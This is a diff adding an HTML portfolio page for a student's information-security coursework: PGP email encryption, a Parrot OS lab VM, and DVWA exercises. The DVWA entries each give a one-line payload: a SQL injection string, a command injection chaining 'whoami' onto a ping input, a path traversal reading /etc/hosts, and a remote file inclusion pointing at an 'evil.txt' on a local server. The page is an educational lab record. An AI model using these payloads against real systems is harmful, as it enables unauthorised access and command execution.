@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Al Christian Limos: Security Lab Portfolio</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --bg:#F3F6F9;
+    --surface:#FFFFFF;
+    --surface-alt:#E8EEF3;
+    --border:#D4DEE6;
+    --text:#10202C;
+    --text-muted:#51677A;
+    --accent:#0E7C84;
+    --accent-2:#2F8F3B;
+    box-sizing:border-box;
+    padding-top:env(safe-area-inset-top,0px);
+    padding-bottom:env(safe-area-inset-bottom,0px);
+  }
+  html{scroll-padding-top:env(safe-area-inset-top,0px);scroll-behavior:smooth;}
+  @media (prefers-color-scheme: dark){
+    :root:not([data-theme="light"]){
+      --bg:#0A1420;
+      --surface:#101B2B;
+      --surface-alt:#16243A;
+      --border:#22314A;
+      --text:#E7EEF5;
+      --text-muted:#94A3B5;
+      --accent:#39C2C9;
+      --accent-2:#7FD858;
+      color-scheme: dark;
+    }
+  }
+  :root[data-theme="dark"]{
+    --bg:#0A1420;
+    --surface:#101B2B;
+    --surface-alt:#16243A;
+    --border:#22314A;
+    --text:#E7EEF5;
+    --text-muted:#94A3B5;
+    --accent:#39C2C9;
+    --accent-2:#7FD858;
+    color-scheme: dark;
+  }
+  *{box-sizing:border-box;}
+  body{
+    margin:0;
+    background:var(--bg);
+    color:var(--text);
+    font-family:'Inter',system-ui,sans-serif;
+    line-height:1.55;
+  }
+  body::before{
+    content:"";
+    position:fixed;
+    inset:0 0 auto;
+    height:env(safe-area-inset-top,0px);
+    background:var(--bg);
+    z-index:10;
+  }
+  h1,h2,h3,.mono{font-family:'JetBrains Mono',ui-monospace,monospace;}
+  a{color:var(--accent);}
+  .wrap{max-width:780px;margin:0 auto;padding:0 20px;}
+
+  header{
+    position:sticky;top:env(safe-area-inset-top,0px);
+    background:color-mix(in srgb, var(--bg) 88%, transparent);
+    backdrop-filter:blur(6px);
+    border-bottom:1px solid var(--border);
+    z-index:5;
+  }
+  header .wrap{display:flex;align-items:center;justify-content:space-between;height:52px;}
+  header .brand{font-weight:700;font-size:0.95rem;}
+  header nav{display:flex;gap:18px;font-size:0.85rem;}
+  header nav a{color:var(--text-muted);text-decoration:none;}
+  header nav a:hover{color:var(--accent);}
+
+  .hero{padding:64px 0 40px;}
+  .hero h1{font-size:clamp(1.8rem,5vw,2.6rem);margin:0 0 6px;line-height:1.15;}
+  .hero .role{color:var(--text-muted);font-size:1rem;margin-bottom:28px;}
+  .term{
+    background:var(--surface);
+    border:1px solid var(--border);
+    border-radius:10px;
+    overflow:hidden;
+    max-width:460px;
+  }
+  .term-bar{display:flex;gap:6px;padding:10px 12px;border-bottom:1px solid var(--border);}
+  .term-bar span{width:10px;height:10px;border-radius:50%;background:var(--border);}
+  .term pre{margin:0;padding:16px 18px 20px;font-family:'JetBrains Mono',monospace;font-size:0.85rem;white-space:pre-wrap;}
+  .term .prompt{color:var(--accent);}
+  .term .ok{color:var(--accent-2);}
+  .cursor{display:inline-block;width:7px;height:1em;background:var(--accent);vertical-align:text-bottom;animation:blink 1s step-end infinite;}
+  @media (prefers-reduced-motion: reduce){.cursor{animation:none;}}
+  @keyframes blink{50%{opacity:0;}}
+
+  section{padding:36px 0;}
+  section h2{font-size:1.1rem;margin:0 0 6px;}
+  .lede{color:var(--text-muted);max-width:60ch;margin:0 0 28px;}
+
+  .group-label{
+    color:var(--text-muted);
+    font-size:0.8rem;
+    font-family:'JetBrains Mono',monospace;
+    margin:28px 0 14px;
+    padding-top:18px;
+    border-top:1px solid var(--border);
+  }
+  .group-label:first-of-type{border-top:none;padding-top:0;}
+
+  .timeline{position:relative;padding-left:18px;border-left:2px solid var(--border);}
+  .entry{position:relative;margin-bottom:22px;background:var(--surface);border:1px solid var(--border);border-radius:10px;padding:18px 20px;}
+  .entry::before{
+    content:"";position:absolute;left:-24px;top:22px;
+    width:9px;height:9px;border-radius:50%;background:var(--accent);
+    border:2px solid var(--bg);
+  }
+  .entry h3{font-size:1rem;margin:0 0 8px;}
+  .entry p{margin:0 0 10px;color:var(--text-muted);font-size:0.94rem;}
+  .tags{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:10px;}
+  .tags span{
+    font-size:0.72rem;font-family:'JetBrains Mono',monospace;
+    color:var(--text-muted);border:1px solid var(--border);
+    padding:2px 8px;border-radius:999px;
+  }
+  .entry code{
+    display:block;background:var(--surface-alt);border:1px solid var(--border);
+    border-radius:6px;padding:8px 12px;font-family:'JetBrains Mono',monospace;
+    font-size:0.82rem;overflow-x:auto;white-space:pre;
+  }
+  .entry code + code{margin-top:6px;}
+
+  .skills{display:flex;flex-wrap:wrap;gap:10px;}
+  .skills span{
+    background:var(--surface);border:1px solid var(--border);
+    padding:7px 14px;border-radius:8px;font-size:0.85rem;
+  }
+
+  footer{border-top:1px solid var(--border);padding:28px 0 40px;color:var(--text-muted);font-size:0.85rem;}
+
+  @media (max-width:600px){
+    header nav{gap:12px;font-size:0.78rem;}
+    .hero{padding:44px 0 28px;}
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="wrap">
+    <div class="brand mono">AL.CHRISTIAN.LIMOS</div>
+    <nav>
+      <a href="#about">About</a>
+      <a href="#labs">Labs</a>
+      <a href="#skills">Skills</a>
+    </nav>
+  </div>
+</header>
+
+<div class="wrap">
+
+  <div class="hero">
+    <h1>Al Christian Limos</h1>
+    <div class="role">Information Assurance &amp; Security — Lab Portfolio</div>
+    <div class="term">
+      <div class="term-bar"><span></span><span></span><span></span></div>
+      <pre><span class="prompt">guest@portfolio:~$</span> whoami
+<span class="ok">al_christian_limos</span>
+<span class="prompt">guest@portfolio:~$</span> cat role.txt
+BSIT student, Information Assurance and Security<span class="cursor"></span></pre>
+    </div>
+  </div>
+
+  <section id="about">
+    <h2>About</h2>
+    <p class="lede">
+      I'm a BSIT student focused on information assurance and security.
+      This page covers the hands-on labs I completed this term: public-key
+      encryption, building an isolated VM lab, and exploiting common web
+      vulnerabilities in DVWA (SQL injection, command injection, and file
+      inclusion) using Burp Suite.
+    </p>
+  </section>
+
+  <section id="labs">
+    <h2>Labs</h2>
+    <p class="lede">A record of the exercises completed, in order, with the core command or payload used in each.</p>
+
+    <div class="group-label">midterm term</div>
+    <div class="timeline">
+
+      <div class="entry">
+        <h3>Public-Key Encryption with Mailvelope (PGP)</h3>
+        <div class="tags"><span>Mailvelope</span><span>PGP</span><span>Gmail</span></div>
+        <p>Generated a public/private key pair, then encrypted and decrypted a test message end to end inside Gmail using the Mailvelope browser extension.</p>
+        <code>-----BEGIN PGP MESSAGE-----</code>
+      </div>
+
+      <div class="entry">
+        <h3>VirtualBox + Parrot Security OS</h3>
+        <div class="tags"><span>VirtualBox</span><span>Parrot OS</span><span>Linux</span></div>
+        <p>Built a virtual machine from scratch (4&nbsp;GB RAM, 2 CPUs, 20+&nbsp;GB disk) and installed Parrot Security OS from its ISO to use as an isolated lab environment.</p>
+      </div>
+
+      <div class="entry">
+        <h3>DVWA: SQL Injection</h3>
+        <div class="tags"><span>DVWA</span><span>SQL Injection</span></div>
+        <p>Fed the User ID field a payload that is always true, returning every row in the users table instead of the one that was asked for.</p>
+        <code>%' or '0'='0</code>
+      </div>
+
+      <div class="entry">
+        <h3>DVWA: Command Injection</h3>
+        <div class="tags"><span>DVWA</span><span>Command Injection</span></div>
+        <p>Chained extra shell commands onto a ping input to reveal the web server's working directory and the OS account it runs as.</p>
+        <code>127.0.0.1 &amp;&amp; whoami</code>
+      </div>
+
+      <div class="entry">
+        <h3>Personal Knowledge System (PKS) — Midterm Project</h3>
+        <div class="tags"><span>Documentation</span><span>Markdown</span></div>
+        <p>Compiled the labs above into a self-contained Markdown knowledge base with screenshots, organized by topic.</p>
+      </div>
+
+    </div>
+
+    <div class="group-label">final term</div>
+    <div class="timeline">
+
+      <div class="entry">
+        <h3>DVWA: File Inclusion (LFI &amp; RFI)</h3>
+        <div class="tags"><span>DVWA</span><span>Burp Suite</span><span>File Inclusion</span></div>
+        <p>Used Burp Suite to intercept the <code style="display:inline;padding:1px 6px;">page</code> parameter. Read a local system file for the LFI step, then pointed it at a payload file hosted on a local Python server to execute a remote command for the RFI step.</p>
+        <code>page=../../../../../../etc/hosts</code>
+        <code>page=http://&lt;host&gt;:8081/evil.txt</code>
+      </div>
+
+    </div>
+  </section>
+
+  <section id="skills">
+    <h2>Skills &amp; Tools</h2>
+    <p class="lede">Used directly across the labs above.</p>
+    <div class="skills">
+      <span>Burp Suite</span>
+      <span>TryHackMe</span>
+      <span>DVWA</span>
+      <span>VirtualBox</span>
+      <span>Parrot OS</span>
+      <span>Mailvelope / PGP</span>
+      <span>Linux CLI</span>
+      <span>Python</span>
+    </div>
+  </section>
+
+  <footer>
+    <div>Al Christian Limos</div>
+    <div>Information Assurance and Security, Final Project</div>
+  </footer>
+
+</div>
+</body>
+</html>
